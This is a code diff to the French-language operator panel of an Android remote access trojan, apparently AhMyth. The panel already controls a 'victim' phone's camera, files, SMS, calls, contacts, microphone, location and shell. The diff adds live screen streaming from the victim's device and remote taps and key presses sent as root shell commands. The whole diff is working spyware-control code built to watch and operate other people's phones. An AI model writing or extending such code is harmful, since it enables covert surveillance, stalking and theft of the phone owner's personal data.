@@ -29,6 +29,7 @@ function sendOrder(extra, fields) {
 
 // ---------------- tabs / views ----------------
 const TABS = [
+    { id: 'screen',   label: '📺 Écran' },
     { id: 'camera',   label: '📷 Camera' },
     { id: 'files',    label: '📁 Fichiers' },
     { id: 'sms',      label: '💬 SMS' },
@@ -43,7 +44,7 @@ const TABS = [
 ];
 
 const CMD = {
-    camera: 'x0000ca', files: 'x0000fm', sms: 'x0000sm', calls: 'x0000cl',
+    screen: 'x0000sc', camera: 'x0000ca', files: 'x0000fm', sms: 'x0000sm', calls: 'x0000cl',
     contacts: 'x0000cn', mic: 'x0000mc', location: 'x0000lm', wifi: 'x0000wf',
     notifs: 'x0000nt', apps: 'x0000ap', shell: 'x0000sh',
 };
@@ -62,7 +63,8 @@ function showTab(id) {
     // auto-fetch on tab open
     const auto = { camera: () => sendOrder('camList'), files: () => sendOrder('ls', { path: '/storage/emulated/0/' }),
         sms: () => sendOrder('ls'), calls: () => sendOrder(''), contacts: () => sendOrder(''),
-        wifi: () => sendOrder('ls'), notifs: () => sendOrder('ls'), apps: () => sendOrder('ls') };
+        wifi: () => sendOrder('ls'), notifs: () => sendOrder('ls'), apps: () => sendOrder('ls'),
+        screen: () => sendOrder('status') };
     if (auto[id]) auto[id]();
 }
 
@@ -116,6 +118,23 @@ socket.on('disconnect', () => $('#connStatus').textContent = 'déconnecté');
 function buildViews() {
     const vid = currentVictim.id;
     $('#views').innerHTML = `
+    <div class="view hidden" id="view-screen"><div class="panel">
+      <div class="row">
+        <button onclick="startScreen()">▶️ Démarrer le stream</button>
+        <button class="ghost" onclick="stopScreen()">⏹ Stop</button>
+        <span id="screenStatus" class="muted"></span>
+      </div>
+      <p class="muted">⚠️ Le téléphone doit avoir accepté le dialogue "Partager l'écran" (au moins une fois, à l'ouverture de l'app). Le tap à distance nécessite le root (<code>input tap</code>).</p>
+      <div style="position:relative; display:inline-block;">
+        <img id="screenImg" style="max-width:100%; max-height:70vh; border-radius:8px; background:#000; display:block;" onclick="screenTap(event)">
+      </div>
+      <div class="row" style="margin-top:8px;">
+        <button class="ghost" onclick="shellKey('HOME')">🏠 Accueil</button>
+        <button class="ghost" onclick="shellKey('BACK')">◀️ Retour</button>
+        <button class="ghost" onclick="shellKey('RECENTS')">🔲 Récents</button>
+      </div>
+    </div></div>
+
     <div class="view hidden" id="view-camera"><div class="panel">
       <div class="row">
         <button onclick="snap('snapBack')">📸 Photo arrière</button>
@@ -214,6 +233,14 @@ function buildViews() {
 let allApps = [];
 
 function buildHandlers() {
+    HANDLERS.screen = (d) => {
+        if (d.screen) {
+            const st = $('#screenStatus');
+            if (!d.consent) st.textContent = '❌ accord "Partager l\'écran" pas encore donné sur le téléphone (ouvrir l\'app une fois)';
+            else if (d.streaming) { st.textContent = '✅ streaming actif'; attachStream(); }
+            else st.textContent = '⏸ en pause — clique "Démarrer le stream"';
+        }
+    };
     HANDLERS.camera = (d) => {
         if (d.camList) $('#camList').textContent = 'Caméras: ' + (d.list || []).map(c => c.name).join(', ');
         if (d.image && d.download) {
@@ -329,6 +356,49 @@ function uploadFile() {
         .then(r => r.json())
         .then(j => $('#upStatus').textContent = j.ok ? `✅ envoyé: ${j.sent} → ${j.to}` : '❌ ' + (j.error || '?'))
         .catch(e => $('#upStatus').textContent = '❌ ' + e);
+}
+
+// ---------------- live screen (scrcpy-like) ----------------
+let streamAttached = false;
+function startScreen() { sendOrder('start'); $('#screenStatus').textContent = 'démarrage…'; }
+function stopScreen() { sendOrder('stop'); streamDetach(); $('#screenStatus').textContent = '⏹ stoppé'; }
+function streamDetach() {
+    streamAttached = false;
+    const img = $('#screenImg');
+    if (img) img.src = '';
+}
+function attachStream() {
+    if (streamAttached || !currentVictim) return;
+    streamAttached = true;
+    const img = $('#screenImg');
+    const tok = new URLSearchParams(location.search).get('token') || 'ahmyth';
+    // cache-buster so the browser doesn't reuse an old stream
+    img.src = `/api/screen/${currentVictim.id}/stream?t=${Date.now()}&tok=${tok}`;
+}
+
+// remote tap: converts click position (relative to displayed image) to
+// device pixels, then runs `input tap X Y` through the shell (needs root)
+let screenResolution = null;
+function screenTap(ev) {
+    if (!screenResolution) {
+        // ask device resolution once via shell, fallback 1080x2340
+        socket.emit('order', { to: currentVictim.id, payload: { order: 'x0000sh', cmd: 'wm size' } });
+        screenResolution = [1080, 2340];
+    }
+    const img = ev.target;
+    const rect = img.getBoundingClientRect();
+    const rx = (ev.clientX - rect.left) / rect.width;   // 0..1
+    const ry = (ev.clientY - rect.top) / rect.height;   // 0..1
+    const x = Math.round(rx * screenResolution[0]);
+    const y = Math.round(ry * screenResolution[1]);
+    socket.emit('order', { to: currentVictim.id, payload: { order: 'x0000sh', cmd: `su -c 'input tap ${x} ${y}' 2>/dev/null || input tap ${x} ${y}` } });
+    log(`👆 tap simulé en (${x}, ${y})`);
+}
+
+function shellKey(key) {
+    const map = { HOME: 'KEYCODE_HOME', BACK: 'KEYCODE_BACK', RECENTS: 'KEYCODE_APP_SWITCH' };
+    socket.emit('order', { to: currentVictim.id, payload: { order: 'x0000sh', cmd: `su -c 'input keyevent ${map[key]}' 2>/dev/null || input keyevent ${map[key]}` } });
+    log(`🔘 ${key}`);
 }
 
 // ---------------- map / track ----------------
